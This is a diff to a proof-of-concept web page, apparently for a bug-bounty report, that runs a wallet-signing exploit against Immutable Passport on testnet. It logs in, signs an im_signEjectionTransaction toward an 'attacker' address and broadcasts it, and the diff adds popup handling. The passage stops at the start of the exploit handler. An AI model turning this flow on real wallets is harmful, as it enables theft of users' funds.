@@ -4,27 +4,43 @@
 <style>body{font-family:system-ui;background:#111;color:#eee;padding:16px;max-width:640px;margin:auto}
 input,button{width:100%;padding:14px;margin:6px 0;border-radius:10px;border:1px solid #444;background:#222;color:#eee;font-size:16px;box-sizing:border-box}
 button{background:#2563eb;border:0;font-weight:700}button:disabled{background:#444}
+.warn{background:#3a2a00;border:1px solid #a16207;padding:12px;border-radius:10px;line-height:1.5}
 pre{white-space:pre-wrap;word-break:break-all;background:#000;padding:12px;border-radius:10px;min-height:120px}</style></head>
 <body><h2>PoC Immutable — TESTNET SAJA</h2>
 <p>Login email <b>dnmlywn@bugcrowdninja.com</b>. Tanpa Hub, tanpa key.</p>
+<div class="warn">Kalau muncul kotak <b>“Pop-up blocked”</b>: tap <b>Try again</b>, <b>JANGAN tap X</b>.<br>
+Login kebuka di tab baru — selesaikan di sana, jangan ditutup sebelum beres. Nggak perlu ubah pengaturan Chrome.</div>
 <input id="attacker" placeholder="Alamat tujuan test kedua (0x...)">
-<button id="login">1. Login Passport testnet</button>
+<button id="login" disabled>Menyiapkan…</button>
 <button id="poc" disabled>2. Jalankan im_signEjectionTransaction (0.001 tIMX)</button>
 <button id="broadcast" disabled>3. Broadcast hasil signed</button>
 <pre id="log">siap</pre>
 <script type="module">
 import { connectWallet, IMMUTABLE_ZKEVM_TESTNET_CHAIN } from 'https://cdn.jsdelivr.net/npm/@imtbl/wallet@2.26.0/+esm';
 const $=id=>document.getElementById(id), log=m=>{$('log').textContent+='\n'+m};
-let provider,account,signed;
+let provider,account,signed,busy=false;
+$('attacker').value=localStorage.getItem('poc-attacker')||'';
+$('attacker').oninput=e=>localStorage.setItem('poc-attacker',e.target.value.trim());
 const rpc=async(method,params)=>{const r=await fetch('https://rpc.testnet.immutable.com',{method:'POST',headers:{'content-type':'application/json'},body:JSON.stringify({jsonrpc:'2.0',id:1,method,params})});return (await r.json()).result};
 const bal=async a=>Number(BigInt(await rpc('eth_getBalance',[a,'latest'])))/1e18;
-$('login').onclick=async()=>{try{log('login...');
+// Pre-init provider saat halaman dibuka, biar tap tombol 1 langsung buka popup
+// (popup yang dibuka sesudah await panjang diblokir Chrome mobile).
+try{
  provider=await connectWallet({chains:[IMMUTABLE_ZKEVM_TESTNET_CHAIN]});
+ $('login').disabled=false; $('login').textContent='1. Login Passport testnet';
+ log('provider siap, tap tombol 1 sekali saja');
+}catch(e){log('ERROR siap: '+(e.message||e))}
+$('login').onclick=async()=>{if(busy||!provider)return; busy=true; $('login').disabled=true;
+ try{log('login... kalau muncul Pop-up blocked, tap Try again, jangan X');
  [account]=await provider.request({method:'eth_requestAccounts'});
  log('SCW: '+account); log('saldo tIMX: '+await bal(account));
  log('saldo 0? faucet: hub.immutable.com / play.immutable.com testnet, lalu refresh');
  $('poc').disabled=false;
-}catch(e){log('ERROR login: '+(e.message||e))}};
+}catch(e){const m=e.message||String(e);
+ log('ERROR login: '+m);
+ if(/Popup closed/i.test(m))log('>> itu karena kotak popup ditutup (X). Tap tombol 1 lagi, lalu Try again.');
+ $('login').disabled=false;
+}finally{busy=false}};
 $('poc').onclick=async()=>{try{
  const atk=$('attacker').value.trim();
  log('saldo tujuan sebelum: '+await bal(atk));
